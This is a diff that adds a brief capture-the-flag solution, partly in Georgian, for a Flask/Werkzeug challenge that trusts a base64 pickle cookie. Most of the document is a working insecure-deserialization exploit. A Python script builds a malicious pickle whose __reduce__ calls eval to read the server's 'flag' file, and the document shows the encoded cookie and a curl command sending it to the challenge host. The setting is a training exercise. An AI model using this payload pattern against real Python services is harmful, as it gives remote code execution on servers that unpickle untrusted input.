@@ -1,0 +1,32 @@
+burpsuite - repeater interceipt on
+
+ჰედერებიდან ორი კრიტიკული დაკვირვება გამოიკვეთა:
+Server: Werkzeug/2.0.3 Python/3.6.9  — backend არის Python (Flask/Werkzeug).
+Set-Cookie: data=gANYCwAAAFRyeSBIYXJkZXIhcQAu  — სერვერი გვიყენებს cookie-ს
+რომლის მნიშვნელობაც გაუგებარ (base64-ის მსგავს) სტრიქონს ჰგავს.
+
+cyberchef: encode from base 64
+
+cat sweet.py 
+ეს სკრიპტი ქმნის **Base64-ით 
+დაკოდირებულ მავნე pickle payload-ს (cookie/token-ს)**, 
+რომელიც მოწყვლადი Python აპლიკაციის მიერ დესერიალიზაციისას 
+იწვევს სერვერზე კოდის შესრულებას და `flag` ფაილის შიგთავსის წაკითხვას.
+
+import pickle
+import base64
+ 
+class Exploit(object):
+    def __reduce__(self):
+        # unpickle-ისას სერვერი შეასრულებs: eval("open('flag','r').read()")
+        return eval, ("open('flag','r').read()", )
+ 
+payload = pickle.dumps(Exploit(), protocol=2)
+cookie  = base64.urlsafe_b64encode(payload).decode()
+print("data=" + cookie)
+                                                                                                                                                                                           
+┌──(kali㉿kali)-[~]
+└─$ python3 sweet.py                                      
+data=gAJjX19idWlsdGluX18KZXZhbApxAFgXAAAAb3BlbignZmxhZycsJ3InKS5yZWFkKClxAYVxAlJxAy4=
+
+curl -s "http://34.179.142.63:30266/dashboard" -b "data=gAJjX19idWlsdGluX18KZXZhbApxAFgXAAAAb3BlbignZmxhZycsJ3InKS5yZWFkKClxAYVxAlJxAy4="
